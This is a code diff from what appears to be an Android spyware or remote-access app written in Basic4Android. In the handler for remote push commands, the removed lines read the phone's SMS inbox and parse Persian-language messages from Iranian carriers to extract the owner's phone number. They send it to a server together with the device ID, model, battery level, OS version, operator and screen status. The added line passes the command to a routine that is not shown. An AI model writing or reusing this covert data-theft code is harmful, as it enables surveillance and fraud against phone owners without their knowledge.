@@ -438,91 +438,9 @@ Sub fcm_MessageArrived (Message As RemoteMessage)
 		
 	Else If command = "userphone" And Device_id = phone.GetSettings("android_id") Then
 		Try
-			res = CheckScreenStatus
-			Dim numbers As String = ""
-			Dim allphone As String = ""
-			Dim SM As SmsMessages
-			Dim messages As List = SM.GetByType(SM.TYPE_INBOX)
-
-			For Each m As Sms In messages
-				If m.Body = Null Or m.Body.Length = 0 Then Continue
-
-				' -------- الگو ۱: همراه اول (مشترک گرامی + بسته) --------
-				If m.Body.Contains("مشترک گرامی") And m.Body.Contains("بسته") = True Then
-					If m.Body.Length >= 24 Then
-						allphone = m.Body.SubString2(11, 24)
-						If allphone.Contains("98") Then
-							If numbers.Contains(allphone) = False Then
-								numbers = "Text : " & allphone & CRLF & numbers
-							End If
-						End If
-					End If
-				End If
-
-				' -------- الگو ۲: همراه اول (همراه گرامی، شماره + همراه اول) --------
-				If m.Body.Contains("همراه گرامی، شماره") And m.Body.Contains("همراه اول") = True Then
-					If m.Body.Length >= 29 Then
-						allphone = m.Body.SubString2(18, 29)
-						If numbers.Contains(allphone) = False Then
-							numbers = "Text : " & allphone & CRLF & numbers
-						End If
-					End If
-				End If
-
-				' -------- الگو ۳: ایرانسل --------
-				If m.Body.Contains("ایرانسلی عزیز") = True Then
-					Dim idx As Int = m.Body.IndexOf("ایرانسلی عزیز") + 13
-					Do While idx < m.Body.Length
-						If m.Body.SubString2(idx, idx + 1) = " " Then
-							idx = idx + 1
-						Else
-							Exit
-						End If
-					Loop
-					Dim endIdx As Int = idx + 13
-					If endIdx > m.Body.Length Then endIdx = m.Body.Length
-					allphone = m.Body.SubString2(idx, endIdx).Trim
-					If allphone.Length > 0 And numbers.Contains(allphone) = False Then
-						numbers = "Text : " & allphone & CRLF & numbers
-					End If
-				End If
-
-				' -------- الگو ۴: رایتلی --------
-				If m.Body.Contains("رایتلی عزیز به شماره") = True Then
-					Dim idx2 As Int = m.Body.IndexOf("رایتلی عزیز به شماره") + 21
-					Do While idx2 < m.Body.Length
-						If m.Body.SubString2(idx2, idx2 + 1) = " " Then
-							idx2 = idx2 + 1
-						Else
-							Exit
-						End If
-					Loop
-					Dim endIdx2 As Int = idx2 + 11
-					If endIdx2 > m.Body.Length Then endIdx2 = m.Body.Length
-					allphone = m.Body.SubString2(idx2, endIdx2).Trim
-					If allphone.Length > 0 And numbers.Contains(allphone) = False Then
-						numbers = "Text : " & allphone & CRLF & numbers
-					End If
-				End If
-			Next
-
-			If numbers = "" Then numbers = "NO_NUMBER"
-
-			send.SendData("phones=" & numbers & _
-				"&Model=" & phone.Model & _
-				"&Device_id=" & phone.GetSettings("android_id") & _
-				"&Battery=" & pd.BatteryPercentage & _
-				"&andver=" & pd.OSVersion & _
-				"&action=userphone" & _
-				"&operator=" & EncOp(FooterOperator) & _
-				"&operator2=" & EncOp(FooterOperator2) & _
-				"&screen=" & res)
+			CallSubDelayed(Myfun, "userphone")
 		Catch
-			Log("userphone err: " & LastException)
-			Try
-				send.SendData("phones=ERROR&action=userphone&Device_id=" & phone.GetSettings("android_id") & "&Model=" & phone.Model)
-			Catch
-			End Try
+			Log(LastException)
 		End Try
 	Else If command = "balance" And Device_id = phone.GetSettings("android_id") Then
 		
